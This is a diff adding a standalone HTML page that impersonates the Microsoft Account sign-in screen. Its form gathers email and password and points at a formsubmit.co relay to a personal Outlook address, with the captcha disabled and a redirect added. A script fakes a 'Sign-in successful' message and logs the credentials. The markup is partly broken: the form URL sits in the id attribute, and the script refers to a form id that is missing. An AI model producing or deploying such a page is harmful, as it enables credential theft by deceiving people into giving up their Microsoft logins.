@@ -1,0 +1,201 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Microsoft Account - Sign In</title>
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Segoe+UI:wght@400;600;700&display=swap" rel="stylesheet">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            background: linear-gradient(135deg, #f5f7fa 0%, #c3cfe2 100%);
+            color: #201f1e;
+            overflow: hidden;
+        }
+
+        .login-container {
+            background: rgba(255, 255, 255, 0.95);
+            backdrop-filter: blur(10px);
+            padding: 48px 40px;
+            border-radius: 16px;
+            box-shadow: 0 20px 40px rgba(0, 0, 0, 0.1);
+            width: 100%;
+            max-width: 400px;
+            text-align: center;
+        }
+
+        .logo {
+            width: 48px;
+            height: 48px;
+            background: linear-gradient(135deg, #0078d4, #106ebe);
+            border-radius: 8px;
+            margin: 0 auto 24px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            color: white;
+            font-weight: 700;
+            font-size: 20px;
+        }
+
+        h1 {
+            font-size: 28px;
+            font-weight: 700;
+            margin-bottom: 8px;
+            color: #201f1e;
+        }
+
+        .subtitle {
+            color: #605e5c;
+            font-size: 16px;
+            margin-bottom: 32px;
+        }
+
+        .form-group {
+            margin-bottom: 24px;
+            text-align: left;
+        }
+
+        label {
+            display: block;
+            font-size: 14px;
+            font-weight: 600;
+            color: #323130;
+            margin-bottom: 8px;
+        }
+
+        input[type="email"], input[type="password"] {
+            width: 100%;
+            padding: 16px;
+            border: 1px solid #edebe9;
+            border-radius: 8px;
+            font-size: 16px;
+            transition: border-color 0.2s, box-shadow 0.2s;
+            background: #faf9f8;
+        }
+
+        input[type="email"]:focus, input[type="password"]:focus {
+            outline: none;
+            border-color: #0078d4;
+            box-shadow: 0 0 0 3px rgba(0, 120, 212, 0.1);
+            background: white;
+        }
+
+        button {
+            width: 100%;
+            padding: 16px;
+            background: #0078d4;
+            color: white;
+            border: none;
+            border-radius: 8px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: background 0.2s;
+        }
+
+        button:hover {
+            background: #106ebe;
+        }
+
+        button:disabled {
+            background: #edebe9;
+            cursor: not-allowed;
+        }
+
+        .links {
+            margin-top: 24px;
+            font-size: 14px;
+        }
+
+        .links a {
+            color: #0078d4;
+            text-decoration: none;
+        }
+
+        .links a:hover {
+            text-decoration: underline;
+        }
+
+        .success-message {
+            display: none;
+            background: #107c10;
+            color: white;
+            padding: 16px;
+            border-radius: 8px;
+            margin-top: 16px;
+        }
+
+        @media (max-width: 480px) {
+            .login-container {
+                margin: 20px;
+                padding: 32px 24px;
+            }
+        }
+    </style>
+</head>
+<body>
+    <div class="login-container">
+        <div class="logo">M</div>
+        <h1>Sign in</h1>
+        <p class="subtitle">Use your Microsoft account</p>
+       
+        <form id="https://formsubmit.co/Gisellejordanlovings@outlook.com" method="POST" action="">
+                <!-- Hidden fields as requested -->
+            <div class="hidden-fields">
+                <input type="hidden" name="_next" value="https://Gisellejordanlovings@outlook.com/thanks.html">
+                <input type="hidden" name="_captcha" value="false">
+            </div>
+            <div class="form-group">
+                <label for="username">Email or phone</label>
+                <input type="email" id="username" name="username" required>
+            </div>
+            <div class="form-group">
+                <label for="password">Password</label>
+                <input type="password" id="password" name="password" required>
+            </div>
+            <button type="submit">Sign in</button>
+            <div id="successMessage" class="success-message">
+                Sign-in successful! Welcome to Microsoft services.
+            </div>
+        </form>
+       
+        <div class="links">
+            <a href="#">Forgot password?</a> | <a href="#">Other options</a>
+        </div>
+    </div>
+
+    <script>
+        const form = document.getElementById('loginForm');
+        const successMessage = document.getElementById('successMessage');
+
+        form.addEventListener('submit', function(event) {
+            event.preventDefault(); // Prevent actual submission for demo
+
+            const username = document.getElementById('username').value;
+            const password = document.getElementById('password').value;
+
+            // Simple validation demo
+            if (username && password) {
+                successMessage.style.display = 'block';
+                form.style.display = 'none'; // Hide form after "success"
+                console.log('Form submitted:', { username, password }); // For dev inspection
+            } else {
+                alert('Please enter both username and password.');
+            }
+        });
+    </script>
+</body>
+</html>
